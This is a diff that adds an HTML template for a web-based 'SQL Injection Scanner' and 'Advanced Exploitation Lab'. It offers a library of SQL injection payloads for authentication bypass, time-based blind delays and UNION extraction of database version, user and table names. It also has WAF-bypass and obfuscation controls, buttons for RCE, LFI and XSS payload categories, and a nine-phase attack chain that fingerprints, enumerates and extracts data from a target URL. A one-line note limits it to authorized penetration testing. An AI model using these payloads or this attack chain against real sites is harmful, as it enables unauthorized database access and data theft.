@@ -1,0 +1,2196 @@
+{% extends 'base.html' %}
+
+{% block title %}SQL Injection Scanner - Cyber Security Scanner{% endblock %}
+{% block extra_head %}
+<style>
+    /* ── Risk Gauge Styles ── */
+    .chart-panel {
+        background: linear-gradient(160deg, rgba(8, 14, 40, 0.7) 0%, rgba(4, 8, 28, 0.85) 100%) !important;
+        border-radius: 10px;
+        padding: 20px;
+        margin-top: 1.5rem;
+        position: relative;
+    }
+
+    .chart-wrapper {
+        position: relative;
+        height: 220px;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        flex-direction: column;
+    }
+
+    .chart-inner {
+        position: absolute;
+        top: 55%;
+        left: 50%;
+        transform: translate(-50%, -50%);
+        text-align: center;
+        display: flex;
+        flex-direction: column;
+        z-index: 5;
+    }
+
+    .chart-inner .score {
+        font-size: 2.8rem;
+        font-weight: 800;
+        line-height: 1;
+        color: #fff;
+        font-family: var(--f-mono);
+        text-shadow: 0 0 20px rgba(255, 255, 255, 0.2);
+    }
+
+    .chart-inner .level {
+        font-size: 0.75rem;
+        font-weight: 700;
+        text-transform: uppercase;
+        letter-spacing: 2px;
+        margin-top: 4px;
+        padding: 2px 8px;
+        border-radius: 4px;
+    }
+
+    .level.risk-Low { color: #10b981; background: rgba(16, 185, 129, 0.1); }
+    .level.risk-Medium { color: #f59e0b; background: rgba(245, 158, 11, 0.1); }
+    .level.risk-High { color: #ef4444; background: rgba(239, 68, 68, 0.1); }
+
+    .gauge-subtitle {
+        margin-top: 10px;
+        font-size: 0.8rem;
+        color: #94a3b8;
+        font-family: var(--f-mono);
+        text-transform: uppercase;
+        letter-spacing: 1px;
+    }
+
+    /* ── Progress Bar ── */
+    .scan-progress-track {
+        width: 100%;
+        height: 4px;
+        background: rgba(255, 255, 255, 0.05);
+        border-radius: 2px;
+        overflow: hidden;
+        margin: 15px 0;
+        display: none;
+    }
+
+    .scan-progress-fill {
+        height: 100%;
+        width: 0%;
+        background: linear-gradient(90deg, var(--c-blue), var(--c-cyan));
+        box-shadow: 0 0 15px var(--c-blue);
+        transition: width 0.4s cubic-bezier(0.22, 1, 0.36, 1);
+    }
+
+    /* ── Synth selects ── */
+    #synthDb,
+    #synthGoal,
+    #synthObf {
+        background: rgba(0, 0, 0, 0.55) !important;
+        border-radius: 5px !important;
+        color: #e2e8f0 !important;
+        padding: 0.4rem 0.6rem !important;
+        transition: border-color 0.2s !important;
+        cursor: pointer !important;
+    }
+
+    #synthDb:focus,
+    #synthGoal:focus,
+    #synthObf:focus {
+        border-color: rgba(14, 165, 233, 0.4) !important;
+        outline: none !important;
+    }
+</style>
+{% endblock %}
+
+
+{% block content %}
+<div class="form-card" style="max-width: 1000px; margin: 0 auto;">
+    <div class="panel">
+        <h2 class="panel-title"><i class="fa-solid fa-spider" style="color:var(--neon-blue);"></i> Advanced SQL
+            Injection & HackBar</h2>
+
+        <!-- Target Inputs (used by Advanced HackBar below) -->
+        <div style="margin-top: 1.5rem;">
+            <div style="display:flex; gap:15px; margin-bottom:15px; flex-wrap: wrap;">
+                <div style="flex:2; min-width: 300px;">
+                    <label class="form-label">Target URL</label>
+                    <div class="input-group" style="padding: 0.5rem;">
+                        <i class="fa-solid fa-code"></i>
+                        <input type="url" id="targetUrl" name="url" placeholder="http://target.com/page?id=1"
+                            autocomplete="off"
+                            oninput="autoDetectParams(this.value)">
+                    </div>
+                </div>
+                <div style="flex:1; min-width: 200px;">
+                    <label class="form-label">HTTP Method</label>
+                    <select id="httpMethod" class="form-control"
+                        style="width:100%; padding:0.5rem; background: rgba(0,0,0,0.5); color:#fff; border: 1px solid rgba(255,255,255,0.1);">
+                        <option value="GET">GET</option>
+                        <option value="POST">POST</option>
+                    </select>
+                </div>
+            </div>
+            <div style="display:flex; gap:15px; margin-bottom:15px; flex-wrap: wrap;">
+                <div style="flex:1; min-width: 200px;">
+                    <label class="form-label">Target Param <span id="paramDetectBadge"
+                            style="display:none; font-size:0.7rem; color:var(--neon-green); margin-left:6px;"><i
+                                class="fa-solid fa-check-circle"></i> auto-detected</span></label>
+                    <div style="display:flex; gap:6px; align-items:center;">
+                        <div class="input-group" style="padding: 0.5rem; flex:1;">
+                            <i class="fa-solid fa-filter"></i>
+                            <input type="text" id="targetParam" placeholder="target_id" autocomplete="off">
+                        </div>
+                        <select id="paramDropdown" onchange="document.getElementById('targetParam').value=this.value"
+                            style="display:none; background:rgba(0,0,0,0.6); border:1px solid rgba(99,179,255,0.25); color:#f0f4ff; padding:6px 8px; border-radius:6px; font-size:0.82rem; max-width:140px;">
+                        </select>
+                    </div>
+                </div>
+                <div style="flex:1; min-width: 200px;">
+                    <label class="form-label">POST Body (if POST)</label>
+                    <div class="input-group" style="padding: 0.5rem;">
+                        <i class="fa-solid fa-align-left"></i>
+                        <input type="text" id="postBodyData" placeholder="param1=val1&param2=val2" autocomplete="off">
+                    </div>
+                </div>
+            </div>
+        </div>
+
+
+        <!-- ── DH HackBar Style Control Toolbar ── -->
+        <h3 style="color:var(--neon-blue); margin-bottom:8px;"><i class="fa-solid fa-toolbox"></i> Advanced HackBar
+            &amp; Matrix Tools</h3>
+        <style>
+            .hb-row {
+                display: flex;
+                gap: 4px;
+                flex-wrap: wrap;
+                margin-bottom: 5px;
+            }
+
+            .hb-btn {
+                padding: 5px 10px;
+                background: rgba(255, 255, 255, 0.06);
+                border: 1px solid rgba(255, 255, 255, 0.12);
+                border-radius: 3px;
+                color: #d1d5db;
+                font-size: 0.75rem;
+                cursor: pointer;
+                font-family: monospace;
+                white-space: nowrap;
+                transition: all 0.15s;
+            }
+
+            .hb-btn:hover {
+                background: rgba(255, 255, 255, 0.13);
+                color: #fff;
+                border-color: rgba(255, 255, 255, 0.3);
+            }
+
+            .hb-nav {
+                font-weight: bold;
+                color: var(--neon-warning);
+                min-width: 28px;
+                text-align: center;
+            }
+
+            .hb-active {
+                border-color: var(--neon-blue) !important;
+                color: var(--neon-blue) !important;
+            }
+            .mode-toggle-container {
+                display: inline-flex;
+                align-items: center;
+                background: rgba(0, 0, 0, 0.45);
+                border: 1px solid rgba(255, 255, 255, 0.08);
+                border-radius: 4px;
+                padding: 2px;
+                margin-left: auto;
+                margin-right: 8px;
+            }
+            .mode-btn {
+                padding: 3px 10px;
+                font-size: 0.68rem;
+                border: none !important;
+                background: transparent !important;
+                border-radius: 3px;
+                color: #9ca3af;
+                cursor: pointer;
+                font-family: monospace;
+                font-weight: bold;
+                transition: all 0.2s;
+            }
+            .mode-btn:hover {
+                color: #fff;
+                background: rgba(255, 255, 255, 0.05) !important;
+            }
+            .mode-btn.active-normal {
+                background: rgba(96, 165, 250, 0.15) !important;
+                color: #60a5fa !important;
+                box-shadow: 0 0 8px rgba(96, 165, 250, 0.2);
+            }
+            .mode-btn.active-aggressive {
+                background: rgba(239, 68, 68, 0.18) !important;
+                color: #f87171 !important;
+                box-shadow: 0 0 10px rgba(239, 68, 68, 0.25);
+            }
+        </style>
+
+        <!-- ROW 1: Navigation + Core Controls -->
+        <div class="hb-row">
+            <button type="button" onclick="hackbarNav(-1)" class="hb-btn hb-nav">&lt;</button>
+            <button type="button" onclick="hackbarNav(1)" class="hb-btn hb-nav">&gt;</button>
+            <button type="button" onclick="_clearLogs()" class="hb-btn" style="color:#ef4444;">Clear</button>
+            <button type="button" onclick="executeSinglePayload()" class="hb-btn"
+                style="color:#22c55e;font-weight:bold;">Execute</button>
+            <button type="button" onclick="hackbarReload()" class="hb-btn">Reload</button>
+            <button type="button" onclick="hackbarStop()" class="hb-btn" style="color:#ef4444;">Stop</button>
+            <button type="button" onclick="hackbarCopy()" class="hb-btn">Copy</button>
+            <button type="button" onclick="hackbarPaste()" class="hb-btn">Paste</button>
+            
+            <!-- Scan Mode Control Toggle -->
+            <div class="mode-toggle-container">
+                <button type="button" id="modeNormalBtn" onclick="setScanMode('normal')" class="mode-btn active-normal"><i class="fa-solid fa-mask"></i> Normal</button>
+                <button type="button" id="modeAggressiveBtn" onclick="setScanMode('aggressive')" class="mode-btn"><i class="fa-solid fa-fire"></i> Aggressive</button>
+            </div>
+            
+            <button type="button" onclick="runAutoScan()" class="hb-btn" style="color:#f59e0b; margin-left:0;"><i
+                    class="fa-solid fa-robot"></i> Auto Scan</button>
+        </div>
+
+        <!-- ROW 2: Payload Categories Row 1 -->
+        <div class="hb-row">
+            <button type="button" onclick="showCat('column_count')" class="hb-btn">Column Count</button>
+            <button type="button" onclick="showCat('union_stmts')" class="hb-btn">Union Statements</button>
+            <button type="button" onclick="showCat('basic_stmts')" class="hb-btn">Basic Statements</button>
+            <button type="button" onclick="showCat('error_based')" class="hb-btn">Error Based</button>
+            <button type="button" onclick="showCat('xpath')" class="hb-btn">XPath Inject</button>
+            <button type="button" onclick="showCat('mssql_cat')" class="hb-btn">MsSQL</button>
+            <button type="button" onclick="showCat('double_query')" class="hb-btn">Double Query</button>
+        </div>
+
+        <!-- ROW 3: Bypass + Special Tools -->
+        <div class="hb-row">
+            <button type="button" onclick="toggleReplacePanel()" class="hb-btn" id="replaceToggleBtn">Replace</button>
+            <button type="button" onclick="runWafTest()" class="hb-btn">WAF Bypass</button>
+            <button type="button" onclick="showCat('order_bypass')" class="hb-btn">Order By Bypass</button>
+            <button type="button" onclick="showCat('union')" class="hb-btn">Union Select</button>
+            <button type="button" onclick="runRogueCrawler()" class="hb-btn" style="color:#eab308;">Rogue Crawl</button>
+            <button type="button" onclick="runAutoColumn()" class="hb-btn" style="color:#818cf8;">Find Columns</button>
+            <button type="button" onclick="showCat('waf_bypass_cat')" class="hb-btn" style="color:#06b6d4;">WAF
+                Keywords</button>
+            <div style="display:flex;align-items:center;gap:4px;margin-left:auto;">
+                <label style="font-size:0.6rem;color:#9ca3af;font-family:monospace;">WAF POWER</label>
+                <input type="range" id="wafIntensity" min="1" max="10" value="5" style="width:55px;">
+            </div>
+        </div>
+
+        <!-- ROW 4: View/Find/Toggles -->
+        <div class="hb-row">
+            <button type="button" onclick="toggleFindPanel()" class="hb-btn">Find</button>
+            <button type="button" onclick="hackbarViewSource()" class="hb-btn">View Source</button>
+            <button type="button" onclick="togglePostData()" class="hb-btn" id="postDataBtn">Post Data: Off</button>
+            <button type="button" onclick="toggleTamperData()" class="hb-btn" id="tamperDataBtn">Tamper Data:
+                Off</button>
+            <button type="button" onclick="runMatrixDiff()" class="hb-btn" style="color:#c084fc;">Matrix Diff</button>
+        </div>
+
+        <!-- Replace Encoder Panel -->
+        <div id="replacePanel"
+            style="display:none;background:rgba(0,0,0,0.5);border:1px solid rgba(255,255,255,0.12);padding:10px;margin-bottom:6px;border-radius:4px;">
+            <div style="color:var(--neon-blue);font-family:monospace;font-size:0.78rem;margin-bottom:6px;">[ REPLACE /
+                ENCODE — operates on Custom Payload Editor ]</div>
+            <div style="display:flex;gap:5px;flex-wrap:wrap;">
+                <button type="button" onclick="doReplace('url')" class="hb-btn">→ URL Encode</button>
+                <button type="button" onclick="doReplace('url_d')" class="hb-btn">→ URL Decode</button>
+                <button type="button" onclick="doReplace('b64')" class="hb-btn">→ Base64</button>
+                <button type="button" onclick="doReplace('b64_d')" class="hb-btn">→ Base64 Decode</button>
+                <button type="button" onclick="doReplace('hex')" class="hb-btn">→ Hex</button>
+                <button type="button" onclick="doReplace('hex_d')" class="hb-btn">→ Hex Decode</button>
+                <button type="button" onclick="doReplace('binary')" class="hb-btn">→ Binary</button>
+                <button type="button" onclick="doReplace('ascii')" class="hb-btn">→ ASCII Codes</button>
+                <button type="button" onclick="doReplace('comment')" class="hb-btn">→ Inline Comment</button>
+                <button type="button" onclick="doReplace('upper')" class="hb-btn">→ UPPERCASE</button>
+                <button type="button" onclick="doReplace('lower')" class="hb-btn">→ lowercase</button>
+            </div>
+        </div>
+
+        <!-- Find in Logs Panel -->
+        <div id="findPanel"
+            style="display:none;background:rgba(0,0,0,0.5);border:1px solid rgba(255,255,255,0.12);padding:8px;margin-bottom:6px;border-radius:4px;">
+            <div style="display:flex;gap:6px;align-items:center;">
+                <input type="text" id="findInput" placeholder="Find in console..."
+                    style="flex:1;padding:5px 8px;background:#000;color:#fff;border:1px solid #374151;font-family:monospace;font-size:0.82rem;border-radius:3px;">
+                <button type="button" onclick="doFind()" class="hb-btn" style="color:#22c55e;">Find</button>
+                <button type="button" onclick="clearFind()" class="hb-btn">Clear</button>
+            </div>
+        </div>
+
+        <!-- Tamper Data Panel -->
+        <div id="tamperPanel"
+            style="display:none;background:rgba(0,0,0,0.5);border:1px solid rgba(255,255,255,0.12);padding:10px;margin-bottom:6px;border-radius:4px;">
+            <div style="color:var(--neon-warning);font-family:monospace;font-size:0.78rem;margin-bottom:6px;">[ TAMPER
+                DATA — Custom Request Headers (JSON) ]</div>
+            <textarea id="tamperHeaders"
+                style="width:100%;height:70px;background:#000;color:#fff;border:1px solid #374151;font-family:monospace;font-size:0.78rem;padding:6px;resize:vertical;border-radius:3px;"
+                placeholder='{"X-Forwarded-For":"127.0.0.1","Cookie":"session=abc","Authorization":"Bearer TOKEN"}'></textarea>
+        </div>
+
+        <!-- Post Data Panel -->
+        <div id="postBodyPanel"
+            style="display:none;background:rgba(0,0,0,0.5);border:1px solid rgba(255,255,255,0.12);padding:10px;margin-bottom:6px;border-radius:4px;">
+            <div style="color:var(--neon-success);font-family:monospace;font-size:0.78rem;margin-bottom:6px;">[ POST
+                BODY DATA ]</div>
+            <textarea id="postBodyData"
+                style="width:100%;height:55px;background:#000;color:#fff;border:1px solid #374151;font-family:monospace;font-size:0.78rem;padding:6px;resize:vertical;border-radius:3px;"
+                placeholder="username=admin&password=test"></textarea>
+        </div>
+
+        <div style="display:flex; gap:15px; margin-bottom: 20px; flex-wrap: wrap;">
+            <!-- God Mode Synthesizer -->
+            <div
+                style="flex:1; background: rgba(0,0,0,0.3); padding: 15px; border: 1px solid rgba(255,255,255,0.1); min-width:300px;">
+                <label class="form-label"><i class="fa-solid fa-flask"></i> God Mode Synthesizer</label>
+                <div style="display:flex; gap:10px; margin-bottom:10px;">
+                    <select id="synthDb" class="form-control"
+                        style="flex:1; padding:0.4rem; background:rgba(0,0,0,0.5); color:#fff; border:1px solid rgba(255,255,255,0.1);">
+                        <option value="mysql">MySQL</option>
+                        <option value="mssql">MSSQL</option>
+                        <option value="postgres">PostgreSQL</option>
+                        <option value="oracle">Oracle</option>
+                    </select>
+                    <select id="synthGoal" class="form-control"
+                        style="flex:1; padding:0.4rem; background:rgba(0,0,0,0.5); color:#fff; border:1px solid rgba(255,255,255,0.1);">
+                        <option value="auth">Auth Bypass</option>
+                        <option value="union">Data Extraction</option>
+                        <option value="error">Error Leak</option>
+                        <option value="time">Time Delay</option>
+                    </select>
+                </div>
+                <div style="display:flex; gap:10px;">
+                    <select id="synthObf" class="form-control"
+                        style="flex:2; padding:0.4rem; background:rgba(0,0,0,0.5); color:#fff; border:1px solid rgba(255,255,255,0.1);">
+                        <option value="none">No Obfuscation</option>
+                        <option value="url">URL Encode</option>
+                        <option value="hex">Hex Encode</option>
+                        <option value="comments">Inline Comments</option>
+                        <option value="spaces">Whitespace Bypass</option>
+                    </select>
+                    <button type="button" onclick="synthesizePayload()" class="btn-scan"
+                        style="flex:1; background: #0ea5e9; font-size: 0.8rem; padding: 0.4rem;">Synthesize</button>
+                </div>
+            </div>
+
+            <!-- Legacy Library -->
+            <div
+                style="flex:1; background: rgba(0,0,0,0.3); padding: 15px; border: 1px solid rgba(255,255,255,0.1); min-width:300px;">
+                <label class="form-label"><i class="fa-solid fa-book"></i> Standard Payload Library</label>
+                <div style="display:flex; gap:10px;">
+                    <select id="payloadLib" class="form-control"
+                        style="flex:2; padding:0.5rem; background: rgba(0,0,0,0.5); color:#fff; border:1px solid rgba(255,255,255,0.1);">
+                        <optgroup label="Authentication Bypass">
+                            <option value="' OR '1'='1">Classic OR 1=1</option>
+                            <option value="' OR 1=1--">OR 1=1 Comment</option>
+                            <option value="admin'--">Admin Bypass</option>
+                        </optgroup>
+                        <optgroup label="Error Based">
+                            <option value="'">Single Quote (')</option>
+                            <option value="\\">Backslash (\)</option>
+                            <option value="') OR ('1'='1">Quote Parenthesis</option>
+                        </optgroup>
+                        <optgroup label="Time Based (Blind)">
+                            <option value="' AND SLEEP(5)--">MySQL SLEEP(5)</option>
+                            <option value="'; WAITFOR DELAY '0:0:5'--">MSSQL WAITFOR(5)</option>
+                            <option value="'; pg_sleep(5)--">Postgres pg_sleep(5)</option>
+                        </optgroup>
+                        <optgroup label="Union Based / Extraction">
+                            <option value="' UNION SELECT version(),user(),database()--">Extract Info</option>
+                            <option value="' UNION SELECT table_name,NULL FROM information_schema.tables--">Extract
+                                Tables</option>
+                        </optgroup>
+                    </select>
+                    <button type="button" onclick="insertPayload()" class="btn-scan"
+                        style="flex:1; background: #3b82f6; font-size: 0.8rem;">Insert <i
+                            class="fa-solid fa-arrow-down"></i></button>
+                </div>
+            </div>
+        </div>
+
+        <!-- ═══ CLASSIFIED PAYLOAD CATEGORIES (DH HackBar Style) ═══ -->
+        <div style="margin-bottom: 20px;">
+            <label class="form-label" style="margin-bottom: 10px;"><i class="fa-solid fa-layer-group"></i> Classified
+                Payload Arsenal — Click category, click payload to load</label>
+            <div id="payloadCatBtns" style="display:flex; flex-wrap:wrap; gap:6px; margin-bottom:10px;">
+                <button type="button" onclick="showCat('rce')" class="cat-btn" style="background:#dc2626;">RCE</button>
+                <button type="button" onclick="showCat('lfi')" class="cat-btn" style="background:#ea580c;">LFI</button>
+                <button type="button" onclick="showCat('xss')" class="cat-btn" style="background:#ca8a04;">XSS</button>
+                <button type="button" onclick="showCat('dios')" class="cat-btn" style="background:#7c3aed;">DIOS</button>
+                <button type="button" onclick="showCat('union')" class="cat-btn" style="background:#16a34a;">Union
+                    Bypass</button>
+                <button type="button" onclick="showCat('auth')" class="cat-btn" style="background:#0284c7;">Auth
+                    Bypass</button>
+                <button type="button" onclick="showCat('postgres')" class="cat-btn"
+                    style="background:#4338ca;">PostgreSQL</button>
+                <button type="button" onclick="showCat('priv')" class="cat-btn" style="background:#7c3aed;">User
+                    Privileges</button>
+                <button type="button" onclick="showCat('admin')" class="cat-btn" style="background:#db2777;">Admin
+                    Finder</button>
+                <button type="button" onclick="showCat('webtools')" class="cat-btn" style="background:#0891b2;">Web
+                    Tools</button>
+                <button type="button" onclick="showCat('useragent')" class="cat-btn" style="background:#475569;">User
+                    Agent</button>
+            </div>
+            <div id="payloadCatPanel"
+                style="display:none; background:rgba(0,0,0,0.5); border:1px solid rgba(255,255,255,0.15); padding:12px; max-height:280px; overflow-y:auto; border-radius:4px;">
+                <div id="payloadCatTitle"
+                    style="color:var(--neon-blue); font-family:monospace; font-weight:bold; margin-bottom:8px; font-size:0.9rem;">
+                </div>
+                <div id="payloadCatList" style="display:flex; flex-direction:column; gap:4px;"></div>
+            </div>
+        </div>
+        <style>
+            .cat-btn {
+                padding: 5px 12px;
+                border: none;
+                border-radius: 4px;
+                color: #fff;
+                font-size: 0.78rem;
+                cursor: pointer;
+                font-weight: bold;
+                font-family: monospace;
+                letter-spacing: 0.5px;
+            }
+
+            .cat-btn:hover {
+                opacity: 0.85;
+                transform: translateY(-1px);
+            }
+
+            .cat-payload-item {
+                padding: 5px 10px;
+                background: rgba(255, 255, 255, 0.04);
+                border-left: 2px solid #374151;
+                cursor: pointer;
+                font-family: monospace;
+                font-size: 0.78rem;
+                color: #d1d5db;
+                word-break: break-all;
+                border-radius: 2px;
+                transition: all 0.15s;
+            }
+
+            .cat-payload-item:hover {
+                border-left-color: var(--neon-blue);
+                background: rgba(59, 130, 246, 0.1);
+                color: #fff;
+            }
+        </style>
+
+        <!-- Custom Payload Executor & Matrix Viewer -->
+        <div
+            style="background: rgba(0,0,0,0.3); padding: 15px; border: 1px solid rgba(255,255,255,0.1); margin-bottom: 20px;">
+            <label class="form-label" style="display:flex; justify-content:space-between;">
+                <span>Custom Payload Editor</span>
+                <label style="cursor:pointer; color:#a1a1aa; font-size:0.8rem;"><input type="checkbox"
+                        id="safeModeToggle" checked style="margin-right:5px;"> Safe Mode (No DROP/UPDATE)</label>
+            </label>
+            <input type="text" id="customPayload" class="form-control"
+                style="width:100%; padding: 0.8rem; background: #000; color: #fff; border: 1px solid var(--neon-blue); font-family: monospace;"
+                placeholder="Enter SQL payload here...">
+
+            <div style="display:flex; gap:10px; margin-top: 10px;">
+                <button type="button" onclick="executeSinglePayload()" class="btn-scan"
+                    style="flex:1; background: #059669;"><i class="fa-solid fa-bolt"></i> Execute Payload</button>
+                <button type="button" onclick="runMatrixDiff()" class="btn-scan" style="flex:1; background: #c026d3;"><i
+                        class="fa-solid fa-code-compare"></i> Matrix Diff (True vs False)</button>
+            </div>
+        </div>
+
+        <!-- Dynamic Output Console -->
+        <div id="hackbarConsole" class="terminal"
+            style="display: none; height: auto; max-height: 400px; overflow-y: auto;">
+            <div class="scanning-bar">> HackBar Terminal...</div>
+            <div id="hackbarLogs"
+                style="margin-top: 10px; font-family: var(--font-mono); font-size: 0.85rem; color: #a1a1aa;"></div>
+        </div>
+
+    </div>
+</div>
+
+<!-- ═══════════════════════════════════════════════════════════════════════════
+     ADVANCED EXPLOITATION LAB — 9 Phase Attack Chain
+     ═══════════════════════════════════════════════════════════════════════ -->
+<style>
+.exploit-lab { max-width:1000px; margin:0 auto 2rem; }
+.exploit-panel {
+    background: linear-gradient(135deg,rgba(8,14,40,0.9) 0%,rgba(4,8,28,0.95) 100%);
+    border: 1px solid rgba(255,255,255,0.07);
+    border-radius: 10px;
+    margin-bottom: 14px;
+    overflow: hidden;
+    transition: border-color 0.2s;
+}
+.exploit-panel:hover { border-color: rgba(99,179,255,0.2); }
+.exploit-header {
+    display: flex; align-items: center; gap: 12px;
+    padding: 13px 18px; cursor: pointer;
+    background: rgba(255,255,255,0.03);
+    border-bottom: 1px solid rgba(255,255,255,0.05);
+    user-select: none;
+}
+.exploit-header:hover { background: rgba(255,255,255,0.055); }
+.exploit-phase-badge {
+    font-size: 0.62rem; font-weight:800; font-family:monospace;
+    padding: 2px 8px; border-radius: 3px; letter-spacing:1px;
+}
+.exploit-title { font-size:0.88rem; font-weight:700; color:#e2e8f0; flex:1; }
+.exploit-chevron { color:#6b7280; font-size:0.75rem; transition: transform 0.2s; }
+.exploit-body { display:none; padding:16px 18px; }
+.exploit-body.open { display:block; }
+.exploit-chevron.open { transform: rotate(90deg); }
+.expl-input-row { display:flex; gap:8px; margin-bottom:10px; flex-wrap:wrap; }
+.expl-input-row input, .expl-input-row select {
+    background: rgba(0,0,0,0.6); border:1px solid rgba(255,255,255,0.1);
+    color:#e2e8f0; padding:6px 10px; border-radius:5px;
+    font-family:monospace; font-size:0.8rem;
+}
+.expl-input-row input { flex:1; min-width:200px; }
+.expl-btn {
+    padding:6px 14px; border:none; border-radius:5px; cursor:pointer;
+    font-family:monospace; font-size:0.78rem; font-weight:700; letter-spacing:0.5px;
+    transition: all 0.18s;
+}
+.expl-btn:hover { transform:translateY(-1px); opacity:0.9; }
+.expl-terminal {
+    background:#000814; border:1px solid rgba(255,255,255,0.08);
+    border-radius:5px; padding:10px 12px; font-family:monospace;
+    font-size:0.78rem; color:#94a3b8; min-height:60px; max-height:260px;
+    overflow-y:auto; white-space:pre-wrap; word-break:break-all;
+    margin-top:10px;
+}
+.expl-grid { display:grid; grid-template-columns:repeat(auto-fill,minmax(160px,1fr)); gap:6px; margin-top:8px; }
+.expl-payload-chip {
+    background:rgba(255,255,255,0.04); border:1px solid rgba(255,255,255,0.08);
+    border-radius:4px; padding:4px 8px; font-family:monospace; font-size:0.7rem;
+    color:#94a3b8; cursor:pointer; transition:all 0.15s; word-break:break-all;
+}
+.expl-payload-chip:hover { background:rgba(99,179,255,0.08); border-color:rgba(99,179,255,0.3); color:#93c5fd; }
+.expl-result-table { width:100%; border-collapse:collapse; margin-top:10px; font-size:0.78rem; }
+.expl-result-table th {
+    background:rgba(255,255,255,0.06); color:#60a5fa;
+    padding:6px 10px; text-align:left; font-family:monospace;
+    border-bottom:1px solid rgba(255,255,255,0.1);
+}
+.expl-result-table td { padding:5px 10px; border-bottom:1px solid rgba(255,255,255,0.05); color:#d1d5db; word-break:break-all; }
+.expl-result-table tr:hover td { background:rgba(255,255,255,0.03); }
+.phase-progress { height:3px; background:rgba(255,255,255,0.06); border-radius:2px; margin:8px 0; overflow:hidden; }
+.phase-progress-fill { height:100%; background:linear-gradient(90deg,#3b82f6,#06b6d4); width:0; transition:width 0.4s; }
+</style>
+
+<div class="exploit-lab form-card" style="max-width:1000px; margin:0 auto 2rem;">
+  <div class="panel">
+    <h2 class="panel-title" style="margin-bottom:16px;">
+      <i class="fa-solid fa-skull-crossbones" style="color:#ef4444;"></i>
+      Advanced Exploitation Lab — 9 Phase Attack Chain
+      <span style="font-size:0.7rem;color:#6b7280;margin-left:10px;font-weight:400;">
+        For authorized penetration testing only
+      </span>
+    </h2>
+
+    <!-- PHASE 1: DB Fingerprint -->
+    <div class="exploit-panel">
+      <div class="exploit-header" onclick="togglePhase('p1')">
+        <span class="exploit-phase-badge" style="background:rgba(239,68,68,0.2);color:#f87171;">PHASE 1</span>
+        <span class="exploit-title"><i class="fa-solid fa-fingerprint"></i> DB Type Fingerprinting (Time-Based Probes)</span>
+        <i class="fa-solid fa-chevron-right exploit-chevron" id="chev-p1"></i>
+      </div>
+      <div class="exploit-body" id="p1">
+        <p style="color:#94a3b8;font-size:0.78rem;margin:0 0 10px;">Detects MySQL, PostgreSQL, MSSQL, Oracle, or SQLite using time-based delay probes and version extraction.</p>
+        <div class="expl-input-row">
+          <input id="p1url" placeholder="http://target.com/page?id=1" />
+          <input id="p1param" placeholder="param (e.g. id)" style="max-width:120px;" />
+          <input id="p1delay" type="number" value="3" min="1" max="10" style="max-width:65px;" title="Delay seconds" />
+          <button class="expl-btn" style="background:#ef4444;" onclick="runPhase1()"><i class="fa-solid fa-play"></i> Fingerprint DB</button>
+        </div>
+        <div class="phase-progress"><div class="phase-progress-fill" id="p1prog"></div></div>
+        <div class="expl-grid" id="p1probes"></div>
+        <div class="expl-terminal" id="p1out">⟳ Ready. Enter target URL and click Fingerprint DB.</div>
+        <div id="p1result" style="margin-top:10px;"></div>
+      </div>
+    </div>
+
+    <!-- PHASE 2: UNION Column Detection -->
+    <div class="exploit-panel">
+      <div class="exploit-header" onclick="togglePhase('p2')">
+        <span class="exploit-phase-badge" style="background:rgba(234,88,12,0.2);color:#fb923c;">PHASE 2</span>
+        <span class="exploit-title"><i class="fa-solid fa-table-columns"></i> Manual UNION Column Detection & Data Extraction</span>
+        <i class="fa-solid fa-chevron-right exploit-chevron" id="chev-p2"></i>
+      </div>
+      <div class="exploit-body" id="p2">
+        <p style="color:#94a3b8;font-size:0.78rem;margin:0 0 10px;">ORDER BY, GROUP BY, and NULL probes to find column count. Then locates string-capable columns and extracts DB schema.</p>
+        <div class="expl-input-row">
+          <input id="p2url" placeholder="http://target.com/page?id=1" />
+          <input id="p2param" placeholder="param" style="max-width:120px;" />
+          <input id="p2max" type="number" value="25" min="1" max="50" style="max-width:65px;" title="Max columns" />
+          <button class="expl-btn" style="background:#f97316;" onclick="runPhase2()"><i class="fa-solid fa-play"></i> Detect Columns</button>
+        </div>
+        <div class="phase-progress"><div class="phase-progress-fill" id="p2prog"></div></div>
+        <div class="expl-terminal" id="p2out">⟳ Ready.</div>
+        <div id="p2result" style="margin-top:10px;"></div>
+      </div>
+    </div>
+
+    <!-- PHASE 3: Blind Time-Based Extraction -->
+    <div class="exploit-panel">
+      <div class="exploit-header" onclick="togglePhase('p3')">
+        <span class="exploit-phase-badge" style="background:rgba(202,138,4,0.2);color:#fbbf24;">PHASE 3</span>
+        <span class="exploit-title"><i class="fa-solid fa-hourglass-half"></i> Blind Time-Based Binary Search Extraction</span>
+        <i class="fa-solid fa-chevron-right exploit-chevron" id="chev-p3"></i>
+      </div>
+      <div class="exploit-body" id="p3">
+        <p style="color:#94a3b8;font-size:0.78rem;margin:0 0 10px;">Extracts data character-by-character via binary search on ASCII values using SLEEP() delays.</p>
+        <div class="expl-input-row">
+          <input id="p3url" placeholder="http://target.com/page?id=1" />
+          <input id="p3param" placeholder="param" style="max-width:120px;" />
+          <select id="p3query" style="flex:1;">
+            <option value="DATABASE()">DATABASE() — current DB name</option>
+            <option value="@@version">@@version — DB version</option>
+            <option value="USER()">USER() — current user</option>
+            <option value="@@datadir">@@datadir — data directory</option>
+            <option value="@@hostname">@@hostname — server hostname</option>
+            <option value="custom">Custom query…</option>
+          </select>
+          <input id="p3custom" placeholder="Custom SQL expression" style="display:none;flex:1;" />
+          <input id="p3delay" type="number" value="3" min="1" max="10" style="max-width:65px;" title="Delay secs" />
+          <button class="expl-btn" style="background:#eab308;" onclick="runPhase3()"><i class="fa-solid fa-play"></i> Extract</button>
+        </div>
+        <div class="phase-progress"><div class="phase-progress-fill" id="p3prog"></div></div>
+        <div class="expl-terminal" id="p3out">⟳ Ready. Uses binary search on ASCII (32–126) for each character position.</div>
+      </div>
+    </div>
+
+    <!-- PHASE 4: Table Enumeration -->
+    <div class="exploit-panel">
+      <div class="exploit-header" onclick="togglePhase('p4')">
+        <span class="exploit-phase-badge" style="background:rgba(22,163,74,0.2);color:#4ade80;">PHASE 4</span>
+        <span class="exploit-title"><i class="fa-solid fa-database"></i> Table Enumeration (information_schema)</span>
+        <i class="fa-solid fa-chevron-right exploit-chevron" id="chev-p4"></i>
+      </div>
+      <div class="exploit-body" id="p4">
+        <p style="color:#94a3b8;font-size:0.78rem;margin:0 0 10px;">Enumerates table names from the current database using time-based blind injection.</p>
+        <div class="expl-input-row">
+          <input id="p4url" placeholder="http://target.com/page?id=1" />
+          <input id="p4param" placeholder="param" style="max-width:120px;" />
